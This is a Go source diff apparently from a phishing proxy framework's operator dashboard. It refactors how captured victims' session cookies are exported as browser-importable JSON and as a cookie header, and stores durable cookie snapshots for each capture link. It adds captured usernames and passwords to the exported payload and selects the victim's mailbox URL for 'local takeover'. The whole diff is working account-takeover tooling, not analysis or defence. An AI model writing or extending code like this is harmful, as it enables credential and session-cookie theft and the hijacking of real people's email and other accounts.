@@ -720,10 +720,319 @@ func cookieExportTargetURL(phishlet string, pl *Phishlet, domains map[string]map
 			return u
 		}
 	}
+	// Prefer a stable order; map iteration used to pick a random cookie host.
+	keys := make([]string, 0, len(domains))
 	for domain := range domains {
-		return "https://" + strings.TrimPrefix(domain, ".")
+		keys = append(keys, domain)
+	}
+	sort.Strings(keys)
+	if len(keys) > 0 {
+		return "https://" + strings.TrimPrefix(keys[0], ".")
 	}
 	return ""
+}
+
+// cookieExport is Cookie-Editor compatible JSON, also used for the durable
+// cookie snapshot kept with each live link so local transfer still works after
+// session history is cleared.
+type cookieExport struct {
+	Name           string  `json:"name"`
+	Value          string  `json:"value"`
+	Domain         string  `json:"domain"`
+	HostOnly       bool    `json:"hostOnly"`
+	Path           string  `json:"path"`
+	Secure         bool    `json:"secure"`
+	HttpOnly       bool    `json:"httpOnly"`
+	SameSite       string  `json:"sameSite"`
+	Session        bool    `json:"session"`
+	ExpirationDate int64   `json:"expirationDate"`
+	StoreID        *string `json:"storeId,omitempty"`
+}
+
+func cookieExportsFromTokens(tokens map[string]map[string]*database.CookieToken) []cookieExport {
+	expiry := time.Now().AddDate(1, 0, 0).Unix()
+	cookies := []cookieExport{}
+	for domain, group := range tokens {
+		for _, tok := range group {
+			if tok == nil || tok.Value == "" {
+				continue
+			}
+			cd, hostOnly, secure, path := exportCookieAttrs(domain, tok)
+			cookies = append(cookies, cookieExport{
+				Name: tok.Name, Value: tok.Value, Domain: cd, HostOnly: hostOnly, Path: path,
+				Secure: secure, HttpOnly: tok.HttpOnly, SameSite: "Lax", Session: false,
+				ExpirationDate: expiry,
+			})
+		}
+	}
+	sort.Slice(cookies, func(i, j int) bool {
+		if cookies[i].Domain == cookies[j].Domain {
+			return cookies[i].Name < cookies[j].Name
+		}
+		return cookies[i].Domain < cookies[j].Domain
+	})
+	return cookies
+}
+
+func cookieHeaderFromExports(cookies []cookieExport) string {
+	parts := make([]string, 0, len(cookies))
+	for _, c := range cookies {
+		parts = append(parts, c.Name+"="+c.Value)
+	}
+	return strings.Join(parts, "; ")
+}
+
+func validExportURL(raw string) string {
+	raw = strings.TrimSpace(raw)
+	if raw == "" {
+		return ""
+	}
+	u, err := url.Parse(raw)
+	if err != nil || u.Host == "" || (u.Scheme != "http" && u.Scheme != "https") {
+		return ""
+	}
+	return raw
+}
+
+func looksLikeLoginURL(raw string) bool {
+	l := strings.ToLower(strings.TrimSpace(raw))
+	if l == "" {
+		return false
+	}
+	for _, needle := range []string{"/signin", "/sign-in", "/login", "/challenge", "/auth/", "login.", "signin."} {
+		if strings.Contains(l, needle) {
+			return true
+		}
+	}
+	return false
+}
+
+// exportTargetURL chooses the page a local takeover should open. Dynamic
+// provider captures carry the verified inbox URL / provider URL in Custom, so
+// they must not fall back to an arbitrary cookie domain (which used to open
+// proton.me or an API host instead of the mailbox).
+func exportTargetURL(phishlet string, pl *Phishlet, custom map[string]string, domains map[string]map[string]*database.CookieToken, lastURL string) string {
+	if strings.EqualFold(phishlet, "dynamic") {
+		if strings.EqualFold(strings.TrimSpace(custom["verification_status"]), "verified") {
+			if u := validExportURL(custom["verification_url"]); u != "" {
+				return u
+			}
+		}
+		if u := validExportURL(custom["provider_url"]); u != "" {
+			return u
+		}
+	}
+	if u := validExportURL(lastURL); u != "" && !looksLikeLoginURL(u) {
+		return u
+	}
+	if u := validExportURL(custom["cookies_target_url"]); u != "" {
+		return u
+	}
+	return cookieExportTargetURL(phishlet, pl, domains)
+}
+
+func (ds *DashboardServer) lastURLForSession(s *database.Session) string {
+	if s == nil || ds == nil || ds.hp == nil || ds.hp.bitm == nil {
+		return ""
+	}
+	tok := strings.TrimSpace(s.Custom["bitm_token"])
+	if tok == "" {
+		return ""
+	}
+	return ds.hp.bitm.profileURLForToken(tok)
+}
+
+func (ds *DashboardServer) sessionTargetURL(s *database.Session) string {
+	if s == nil {
+		return ""
+	}
+	var pl *Phishlet
+	if ds != nil && ds.cfg != nil {
+		pl, _ = ds.cfg.GetPhishlet(s.Phishlet)
+	}
+	return exportTargetURL(s.Phishlet, pl, s.Custom, s.CookieTokens, ds.lastURLForSession(s))
+}
+
+func linkSnapshotCookieCount(link *database.BitmLink) int {
+	if link == nil {
+		return 0
+	}
+	raw := strings.TrimSpace(link.Custom["cookies_json"])
+	if raw == "" {
+		return 0
+	}
+	var cookies []cookieExport
+	if json.Unmarshal([]byte(raw), &cookies) != nil {
+		return 0
+	}
+	return len(cookies)
+}
+
+func snapshotCookieLink(link *database.BitmLink, tokens map[string]map[string]*database.CookieToken, targetURL string) {
+	if link == nil {
+		return
+	}
+	cookies := cookieExportsFromTokens(tokens)
+	if len(cookies) == 0 {
+		return
+	}
+	raw, err := json.Marshal(cookies)
+	if err != nil {
+		return
+	}
+	if link.Custom == nil {
+		link.Custom = map[string]string{}
+	}
+	link.Custom["cookies_json"] = string(raw)
+	if u := validExportURL(targetURL); u != "" {
+		link.Custom["cookies_target_url"] = u
+	}
+	link.CookieCount = len(cookies)
+}
+
+func (ds *DashboardServer) cookiePayloadForSession(s *database.Session, link *database.BitmLink) map[string]interface{} {
+	if s == nil {
+		return nil
+	}
+	if link == nil && ds != nil && ds.db != nil {
+		if tok := strings.TrimSpace(s.Custom["bitm_token"]); tok != "" {
+			if l, err := ds.db.GetBitmLink(tok); err == nil {
+				link = l
+			}
+		}
+	}
+	cookies := cookieExportsFromTokens(s.CookieTokens)
+	targetURL := ds.sessionTargetURL(s)
+	custom := s.Custom
+	var lc map[string]string
+	var linkToken, linkLabel string
+	sessionID := interface{}(s.Id)
+	if link != nil {
+		lc = link.Custom
+		linkToken = link.Token
+		linkLabel = link.Label
+		if link.SessionDbId > 0 {
+			sessionID = link.SessionDbId
+		} else if link.SessionId != "" {
+			sessionID = link.SessionId
+		}
+		if u := validExportURL(link.Custom["cookies_target_url"]); u != "" {
+			targetURL = u
+		} else if !strings.EqualFold(link.Phishlet, s.Phishlet) {
+			var pl *Phishlet
+			if ds != nil && ds.cfg != nil {
+				pl, _ = ds.cfg.GetPhishlet(link.Phishlet)
+			}
+			if u := exportTargetURL(link.Phishlet, pl, link.Custom, s.CookieTokens, ""); u != "" {
+				targetURL = u
+			}
+		}
+	}
+	username := firstNonEmpty(s.Username, linkUsername(link))
+	password := firstNonEmpty(s.Password, linkPassword(link))
+	return map[string]interface{}{
+		"session_id":     sessionID,
+		"link_token":     linkToken,
+		"link_label":     linkLabel,
+		"phishlet":       s.Phishlet,
+		"kind":           linkKind(link, s.Phishlet),
+		"username":       username,
+		"password":       password,
+		"remote_addr":    s.RemoteAddr,
+		"landing_url":    s.LandingURL,
+		"create_time":    s.CreateTime,
+		"cookies":        cookies,
+		"target_url":     targetURL,
+		"takeover_url":   s.Custom["bitm_takeover_url"],
+		"provider_label": firstNonEmpty(custom["provider_label"], linkCustom(lc, "provider_label")),
+		"provider_host":  firstNonEmpty(custom["provider_host"], linkCustom(lc, "provider_host")),
+		"provider_url":   firstNonEmpty(custom["provider_url"], linkCustom(lc, "provider_url")),
+		"campaign":       firstNonEmpty(custom["campaign"], linkCustom(lc, "campaign")),
+		"status":         firstNonEmpty(custom["verification_status"], linkCustom(lc, "verification_status")),
+		"count":          len(cookies),
+		"cookie_header":  cookieHeaderFromExports(cookies),
+	}
+}
+
+func linkUsername(link *database.BitmLink) string {
+	if link == nil {
+		return ""
+	}
+	return link.Username
+}
+func linkPassword(link *database.BitmLink) string {
+	if link == nil {
+		return ""
+	}
+	return link.Password
+}
+func linkCustom(custom map[string]string, key string) string {
+	if custom == nil {
+		return ""
+	}
+	return custom[key]
+}
+func linkKind(link *database.BitmLink, fallback string) string {
+	if link != nil && link.Kind != "" {
+		return link.Kind
+	}
+	if link != nil && link.Phishlet != "" {
+		return link.Phishlet
+	}
+	return fallback
+}
+
+func (ds *DashboardServer) cookiePayloadForLink(link *database.BitmLink) map[string]interface{} {
+	if link == nil {
+		return nil
+	}
+	var cookies []cookieExport
+	if raw := strings.TrimSpace(link.Custom["cookies_json"]); raw != "" {
+		_ = json.Unmarshal([]byte(raw), &cookies)
+	}
+	if len(cookies) == 0 {
+		return nil
+	}
+	targetURL := validExportURL(link.Custom["cookies_target_url"])
+	if targetURL == "" {
+		var pl *Phishlet
+		if ds != nil && ds.cfg != nil {
+			pl, _ = ds.cfg.GetPhishlet(link.Phishlet)
+		}
+		lastURL := ""
+		if ds != nil && ds.hp != nil && ds.hp.bitm != nil {
+			lastURL = ds.hp.bitm.profileURLForToken(link.Token)
+		}
+		targetURL = exportTargetURL(link.Phishlet, pl, link.Custom, nil, lastURL)
+	}
+	sessionID := interface{}(link.SessionId)
+	if link.SessionDbId > 0 {
+		sessionID = link.SessionDbId
+	}
+	status := link.Custom["verification_status"]
+	if status == "" && link.CookieCount > 0 {
+		status = "verified"
+	}
+	return map[string]interface{}{
+		"session_id":     sessionID,
+		"link_token":     link.Token,
+		"link_label":     link.Label,
+		"phishlet":       link.Phishlet,
+		"kind":           linkKind(link, link.Phishlet),
+		"username":       link.Username,
+		"password":       link.Password,
+		"landing_url":    link.LandingURL,
+		"cookies":        cookies,
+		"target_url":     targetURL,
+		"takeover_url":   link.TakeoverURL,
+		"provider_label": link.Custom["provider_label"],
+		"provider_host":  link.Custom["provider_host"],
+		"provider_url":   link.Custom["provider_url"],
+		"campaign":       link.Custom["campaign"],
+		"status":         status,
+		"count":          len(cookies),
+		"cookie_header":  cookieHeaderFromExports(cookies),
+	}
 }
 
 func (ds *DashboardServer) handleSessionCookies(w http.ResponseWriter, r *http.Request) {
@@ -741,65 +1050,55 @@ func (ds *DashboardServer) handleSessionCookies(w http.ResponseWriter, r *http.R
 		jsonErr(w, 404, "session not found")
 		return
 	}
-
-	type cookieExport struct {
-		Name           string  `json:"name"`
-		Value          string  `json:"value"`
-		Domain         string  `json:"domain"`
-		HostOnly       bool    `json:"hostOnly"`
-		Path           string  `json:"path"`
-		Secure         bool    `json:"secure"`
-		HttpOnly       bool    `json:"httpOnly"`
-		SameSite       string  `json:"sameSite"`
-		Session        bool    `json:"session"`
-		ExpirationDate int64   `json:"expirationDate"`
-		StoreID        *string `json:"storeId"`
+	payload := ds.cookiePayloadForSession(s, nil)
+	if payload == nil {
+		jsonErr(w, 404, "session not found")
+		return
 	}
+	writeJSON(w, 200, payload)
+}
 
-	expiry := time.Now().AddDate(1, 0, 0).Unix()
-	cookies := []cookieExport{}
-	for domain, group := range s.CookieTokens {
-		for _, tok := range group {
-			cd, hostOnly, secure, path := exportCookieAttrs(domain, tok)
-			cookies = append(cookies, cookieExport{
-				Name: tok.Name, Value: tok.Value, Domain: cd, HostOnly: hostOnly, Path: path,
-				Secure: secure, HttpOnly: tok.HttpOnly, SameSite: "Lax", Session: false,
-				ExpirationDate: expiry,
-			})
+func (ds *DashboardServer) handleBitmLinkCookies(w http.ResponseWriter, r *http.Request) {
+	token := strings.TrimSpace(r.PathValue("token"))
+	if token == "" || ds.db == nil {
+		jsonErr(w, 404, "capture link not found")
+		return
+	}
+	link, err := ds.db.GetBitmLink(token)
+	if err != nil || link == nil {
+		jsonErr(w, 404, "capture link not found")
+		return
+	}
+	if !ds.bitmLinkInScope(r, link) {
+		jsonErr(w, 404, "capture link not found")
+		return
+	}
+	var s *database.Session
+	if link.SessionDbId > 0 {
+		if row, err := ds.db.GetSessionById(link.SessionDbId); err == nil {
+			s = row
 		}
 	}
-	sort.Slice(cookies, func(i, j int) bool {
-		if cookies[i].Domain == cookies[j].Domain {
-			return cookies[i].Name < cookies[j].Name
+	if s == nil && link.SessionId != "" {
+		if row, err := ds.db.GetSessionBySid(link.SessionId); err == nil {
+			s = row
 		}
-		return cookies[i].Domain < cookies[j].Domain
-	})
-
-	targetURL := ""
-	if pl, err := ds.cfg.GetPhishlet(s.Phishlet); err == nil {
-		targetURL = cookieExportTargetURL(s.Phishlet, pl, s.CookieTokens)
-	} else {
-		targetURL = cookieExportTargetURL(s.Phishlet, nil, s.CookieTokens)
 	}
-
-	headerParts := make([]string, 0, len(cookies))
-	for _, c := range cookies {
-		headerParts = append(headerParts, c.Name+"="+c.Value)
+	var payload map[string]interface{}
+	if s != nil {
+		payload = ds.cookiePayloadForSession(s, link)
 	}
-
-	writeJSON(w, 200, map[string]interface{}{
-		"session_id":    id,
-		"phishlet":      s.Phishlet,
-		"username":      s.Username,
-		"remote_addr":   s.RemoteAddr,
-		"landing_url":   s.LandingURL,
-		"create_time":   s.CreateTime,
-		"cookies":       cookies,
-		"target_url":    targetURL,
-		"takeover_url":  s.Custom["bitm_takeover_url"],
-		"count":         len(cookies),
-		"cookie_header": strings.Join(headerParts, "; "),
-	})
+	if payload == nil || payload["count"].(int) == 0 {
+		payload = ds.cookiePayloadForLink(link)
+	}
+	if payload == nil || payload["count"].(int) == 0 {
+		jsonErr(w, 404, "live link has no saved cookies")
+		return
+	}
+	if payload["target_url"] == "" {
+		payload["target_url"] = ds.sessionTargetURL(s)
+	}
+	writeJSON(w, 200, payload)
 }
 
 // ===========================================================================
@@ -2597,6 +2896,11 @@ func (ds *DashboardServer) handleDashboardUsersSet(w http.ResponseWriter, r *htt
 	for _, n := range ds.cfg.GetPhishletNames() {
 		known[n] = true
 	}
+	// Campaign leads ("campaign") and extra-provider captures ("dynamic") are
+	// virtual session phishlets, not YAML files, but scoped dashboard users
+	// need to be able to select them.
+	known["campaign"] = true
+	known["dynamic"] = true
 	seen := map[string]bool{}
 	out := make([]DashboardUser, 0, len(payload.Users))
 	for _, in := range payload.Users {
